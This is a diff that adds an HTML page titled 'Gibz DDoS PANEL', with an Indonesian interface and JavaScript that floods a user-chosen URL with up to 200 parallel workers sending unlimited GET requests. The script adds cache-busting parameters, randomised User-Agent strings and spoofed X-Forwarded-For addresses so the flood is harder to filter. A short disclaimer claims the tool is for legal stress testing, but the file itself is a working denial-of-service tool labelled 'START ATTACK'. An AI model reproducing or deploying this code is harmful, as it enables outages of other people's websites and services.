@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Gibz DDoS PANEL - STRESS TEST</title>
+    <style>
+        body {
+            background: #0a0a0a;
+            font-family: 'Courier New', monospace;
+            color: #ff4444;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            max-width: 800px;
+            margin: auto;
+            background: #111;
+            border: 2px solid #ff0000;
+            border-radius: 20px;
+            padding: 25px;
+            box-shadow: 0 0 25px rgba(255,0,0,0.3);
+        }
+        h1 {
+            text-align: center;
+            color: #ff6666;
+            text-shadow: 0 0 5px red;
+        }
+        input, button {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            background: #222;
+            border: 1px solid #ff4444;
+            color: #ffaa88;
+            font-family: monospace;
+            font-weight: bold;
+            border-radius: 8px;
+        }
+        button {
+            background: #8b0000;
+            cursor: pointer;
+            transition: 0.1s linear;
+        }
+        button:hover {
+            background: #ff0000;
+            color: black;
+            transform: scale(0.98);
+        }
+        .status {
+            background: #000;
+            padding: 10px;
+            height: 200px;
+            overflow-y: scroll;
+            font-size: 12px;
+            border: 1px solid #aa3333;
+            margin-top: 15px;
+        }
+        .stat {
+            display: flex;
+            justify-content: space-between;
+            margin: 10px 0;
+        }
+        .red {
+            color: #ff8888;
+        }
+        hr {
+            border-color: #aa3333;
+        }
+        .warning {
+            background: #2a0000;
+            padding: 8px;
+            border-left: 4px solid red;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>💀 GIBZ DDoS STRESS TOOL 💀</h1>
+    <div class="warning">
+        ⚠️ GUNAKAN UNTUK TESTING SERVER SENDIRI ATAU DENGAN IZIN! ⚠️<br>
+        Serangan DDoS ilegal bisa dipenjara. Gue cuma kasih alat buat belajar defense.
+    </div>
+    <div class="stat">
+        <span>🎯 Target URL:</span>
+        <input type="text" id="targetUrl" placeholder="http://localhost:8080 atau https://target.com/page" value="http://127.0.0.1:8080/">
+    </div>
+    <div class="stat">
+        <span>⚡ Jumlah Thread (1-200):</span>
+        <input type="number" id="threads" min="1" max="200" value="50">
+    </div>
+    <div class="stat">
+        <span>🔁 Request per thread (0 = infinite):</span>
+        <input type="number" id="requests" min="0" value="1000">
+    </div>
+    <button id="startBtn">🔥 START ATTACK 🔥</button>
+    <button id="stopBtn" disabled>🛑 STOP ATTACK 🛑</button>
+    <div class="status" id="logPanel">
+        [INFO] Panel siap. Masukkan target dan mulai.<br>
+    </div>
+</div>
+
+<script>
+    (function() {
+        let active = false;
+        let workers = [];
+        let totalSent = 0;
+        let totalSuccess = 0;
+        let totalFailed = 0;
+        let logElement = document.getElementById('logPanel');
+        let startBtn = document.getElementById('startBtn');
+        let stopBtn = document.getElementById('stopBtn');
+        let targetInput = document.getElementById('targetUrl');
+        let threadsInput = document.getElementById('threads');
+        let requestsInput = document.getElementById('requests');
+
+        function addLog(msg, isError = false) {
+            const p = document.createElement('div');
+            p.innerHTML = `[${new Date().toLocaleTimeString()}] ${msg}`;
+            p.style.color = isError ? '#ff8888' : '#88ff88';
+            logElement.appendChild(p);
+            p.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+            // batasi log terlalu banyak
+            while(logElement.children.length > 150) logElement.removeChild(logElement.firstChild);
+        }
+
+        function updateStatDisplay() {
+            // optional update title
+            document.title = `🔥 DDoS | Sent: ${totalSent} | OK: ${totalSuccess} | FAIL: ${totalFailed}`;
+        }
+
+        class AttackWorker {
+            constructor(url, totalRequests, workerId) {
+                this.url = url;
+                this.totalRequests = totalRequests;
+                this.workerId = workerId;
+                this.running = true;
+                this.sent = 0;
+                this.success = 0;
+                this.failed = 0;
+                this.abortController = null;
+            }
+
+            async start() {
+                while(this.running && (this.totalRequests === 0 || this.sent < this.totalRequests)) {
+                    if(!active) {
+                        this.running = false;
+                        break;
+                    }
+                    try {
+                        this.abortController = new AbortController();
+                        const signal = this.abortController.signal;
+                        // random query param buat bypass cache
+                        const rand = Math.random().toString(36);
+                        let separator = this.url.includes('?') ? '&' : '?';
+                        const finalUrl = `${this.url}${separator}_=${rand}&_brutal=${Date.now()}`;
+                        const startTime = performance.now();
+                        const response = await fetch(finalUrl, {
+                            method: 'GET',
+                            mode: 'no-cors', // biar gak error CORS, tapi response opaque
+                            cache: 'no-store',
+                            signal: signal,
+                            headers: {
+                                'User-Agent': `GibzBot/${Math.floor(Math.random()*1000)}`,
+                                'X-Forwarded-For': `${Math.floor(Math.random()*255)}.${Math.floor(Math.random()*255)}.${Math.floor(Math.random()*255)}.${Math.floor(Math.random()*255)}`
+                            }
+                        });
+                        const elapsed = performance.now() - startTime;
+                        // karena no-cors, response.status gak bisa diakses, kita asumsikan berhasil selama gak error
+                        this.success++;
+                        totalSuccess++;
+                        totalSent++;
+                        addLog(`[Worker ${this.workerId}] ✅ Request ${this.sent+1} success (${elapsed.toFixed(0)}ms)`);
+                    } catch(e) {
+                        this.failed++;
+                        totalFailed++;
+                        totalSent++;
+                        addLog(`[Worker ${this.workerId}] ❌ Failed: ${e.message.substring(0,50)}`, true);
+                    }
+                    this.sent++;
+                    updateStatDisplay();
+                    // small delay biar gak nge-freeze browser
+                    await new Promise(r => setTimeout(r, 1));
+                }
+                addLog(`[Worker ${this.workerId}] Selesai. Sukses: ${this.success}, Gagal: ${this.failed}`);
+            }
+
+            stop() {
+                this.running = false;
+                if(this.abortController) {
+                    this.abortController.abort();
+                }
+            }
+        }
+
+        async function startAttack() {
+            if(active) {
+                addLog("⚠️ Attack sudah berjalan. Stop dulu.", true);
+                return;
+            }
+            let targetUrl = targetInput.value.trim();
+            if(!targetUrl) {
+                addLog("❌ Target URL kosong!", true);
+                return;
+            }
+            if(!targetUrl.startsWith('http')) {
+                targetUrl = 'http://' + targetUrl;
+            }
+            let threadCount = parseInt(threadsInput.value);
+            let maxRequestsPerThread = parseInt(requestsInput.value);
+            if(isNaN(threadCount) || threadCount < 1) threadCount = 10;
+            if(isNaN(maxRequestsPerThread)) maxRequestsPerThread = 0;
+            threadCount = Math.min(threadCount, 200);
+            
+            active = true;
+            startBtn.disabled = true;
+            stopBtn.disabled = false;
+            totalSent = 0;
+            totalSuccess = 0;
+            totalFailed = 0;
+            updateStatDisplay();
+            addLog(`🔥 MULAI SERANGAN ke ${targetUrl} dengan ${threadCount} thread, ${maxRequestsPerThread === 0 ? 'INFINITE' : maxRequestsPerThread} req/thread`);
+            
+            workers = [];
+            for(let i=0; i<threadCount; i++) {
+                const worker = new AttackWorker(targetUrl, maxRequestsPerThread, i+1);
+                workers.push(worker);
+                // jalankan async tanpa await biar paralel
+                worker.start().catch(e => addLog(`Worker error: ${e}`, true));
+                // sedikit jeda antar spawn biar gak overload CPU
+                await new Promise(r => setTimeout(r, 5));
+            }
+        }
+
+        async function stopAttack() {
+            if(!active) return;
+            active = false;
+            addLog("🛑 Menghentikan semua thread...");
+            for(let w of workers) {
+                w.stop();
+            }
+            workers = [];
+            startBtn.disabled = false;
+            stopBtn.disabled = true;
+            addLog("✅ Serangan dihentikan. Total request dikirim: " + totalSent);
+        }
+
+        startBtn.addEventListener('click', startAttack);
+        stopBtn.addEventListener('click', stopAttack);
+        
+        // reset stats saat ganti target?
+        addLog("💀 Gibz DDoS Panel aktif. Hanya untuk stress test legal! 💀");
+    })();
+</script>
+</body>
+</html>
